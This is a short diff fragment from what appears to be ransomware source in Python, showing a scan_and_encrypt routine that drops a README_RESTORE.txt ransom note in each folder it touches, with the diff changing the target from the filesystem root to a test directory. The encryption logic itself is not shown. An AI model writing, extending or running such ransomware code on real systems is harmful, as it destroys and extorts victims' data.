@@ -85,4 +85,4 @@ def scan_and_encrypt(current_directory):
                 # Drop instructions in every folder touched
                 write_file(os.path.join(os.path.dirname(new_path), "README_RESTORE.txt"), RANSOM_NOTE)
 
-scan_and_encrypt("/")
+scan_and_encrypt("/home/user/test_directory")
